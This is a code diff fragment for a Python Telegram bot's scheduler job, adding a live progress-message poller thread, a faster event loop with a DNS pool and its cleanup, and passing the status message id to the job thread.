     _sched_runtime["stage"] = "Stage 1/3: Scanning DBs"
     _sched_runtime["progress"] = f"0/{len(urls)} DBs"
 
+    stop_poll = threading.Event()
+    if notify_cid and status_mid:
+        def _live_sched_poller():
+            first = True
+            while not stop_poll.is_set():
+                stop_poll.wait(1.0 if first else 3.5)
+                first = False
+                if stop_poll.is_set() or not _sched_runtime["running"]:
+                    break
+                elapsed_s = int(time.time() - _sched_runtime["started_at"])
+                live_txt = (
+                    f"⚡ <b>SCHEDULER LIVE PIPELINE</b>\n"
+                    f"━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
+                    f"📌 <b>Stage:</b> <code>{_sched_runtime['stage']}</code>\n"
+                    f"📊 <b>Progress:</b> <code>{_sched_runtime['progress']}</code>\n"
+                    f"⏱️ <b>Elapsed:</b> <code>{elapsed_s}s</code>\n"
+                    f"━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
+                    f"<i>4-Cluster Parallel Engine Active</i>"
+                )
+                edit_telegram_message(notify_cid, status_mid, live_txt, reply_markup=scheduler_menu_keyboard(cfg))
+        threading.Thread(target=_live_sched_poller, daemon=True).start()
+
     t0 = time.time()
     total_devs = 0
     ok_devs = 0
@@ -2290,8 +2420,7 @@ def _run_scheduler_job(notify_cid: int = None):
     del_pat = cfg.get("delete_pattern", "").strip()
     stopped = False
 
-    loop = asyncio.new_event_loop()
-    asyncio.set_event_loop(loop)
+    loop, dns_pool = _new_fast_loop(256)
     try:
         # Stage 1: Fetch all devices
         db_map = loop.run_until_complete(_sched_fetch_all(urls))
@@ -2325,7 +2454,9 @@ def _run_scheduler_job(notify_cid: int = None):
         if notify_cid:
             send_telegram_message(notify_cid, f"❌ <b>Scheduler Job Error:</b> {html.escape(str(e))}")
     finally:
+        stop_poll.set()
         loop.close()
+        dns_pool.shutdown(wait=False)
         _sched_runtime["running"] = False
         _sched_runtime["stage"] = "Idle"
         _sched_runtime["progress"] = ""
@@ -2928,7 +3059,7 @@ def on_callback(call):
         cfg["owner_cid"] = cid
         _save_sched_cfg(cfg)
         safe_answer_cb(call.id, "⚡ Launching Scheduler Job now...")
-        threading.Thread(target=_run_scheduler_job, args=(cid,), daemon=True).start()
+        threading.Thread(target=_run_scheduler_job, args=(cid, mid), daemon=True).start()
         edit_telegram_message(
             cid, mid,
             "⚡ <b>SCHEDULER JOB LAUNCHED!</b>\n"
@@ -3077,7 +3208,7 @@ def on_callback(call):
         cfg["owner_cid"] = cid
         _save_sched_cfg(cfg)
         safe_answer_cb(call.id, "⚡ Launching Scheduler Job now...")
-        threading.Thread(target=_run_scheduler_job, args=(cid,), daemon=True).start()
+        threading.Thread(target=_run_scheduler_job, args=(cid, mid), daemon=True).start()
         edit_telegram_message(
             cid, mid,
             "⚡ <b>SCHEDULER JOB LAUNCHED!</b>\n"
